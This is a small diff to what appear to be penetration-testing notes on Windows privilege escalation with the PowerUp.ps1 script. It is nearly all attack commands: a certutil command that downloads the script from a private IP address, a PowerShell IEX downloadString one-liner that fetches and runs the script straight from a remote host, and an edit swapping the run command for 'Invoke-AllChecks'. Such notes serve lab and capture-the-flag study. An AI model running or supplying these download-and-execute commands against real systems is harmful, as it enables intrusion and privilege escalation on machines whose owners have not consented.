@@ -15,4 +15,4 @@
 Download and run
 * Can download but not able to run: `certutil.exe -urlcache -split -f http://192.168.136.133/PowerUp.ps1 PowerUp.ps1`
 * `PS > IEX(New-Object Net.WebClient).downloadString('http://10.10.14.14/PowerUp.ps1')`
-* `.\PowerUp.ps1`
+* `Invoke-AllChecks` <=================== Check for PoE!!!!
